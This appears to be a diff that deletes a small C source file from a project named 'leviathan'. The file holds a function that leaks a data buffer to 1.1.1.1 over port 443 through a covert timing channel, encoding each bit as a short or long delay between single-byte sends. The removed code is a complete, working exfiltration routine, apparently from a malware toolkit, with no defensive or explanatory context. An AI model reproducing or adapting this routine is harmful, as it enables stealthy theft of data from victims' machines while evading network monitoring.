@@ -1,2 +1,0 @@
-#include "../include/leviathan.h"
-void lv_stego_tcp_timing(u8*d,u32 l){SOCKET s=socket(AF_INET,SOCK_STREAM,0);struct sockaddr_in a={AF_INET,htons(443)};a.sin_addr.s_addr=inet_addr("1.1.1.1");if(connect(s,(struct sockaddr*)&a,sizeof(a))!=0){closesocket(s);return;}for(u32 i=0;i<l;i++){u8 byte=d[i];for(int bit=0;bit<8;bit++){send(s,".",1,0);int is_one=(byte>>(7-bit))&1;Sleep(is_one?120:40);}}send(s,"END",3,0);closesocket(s);}
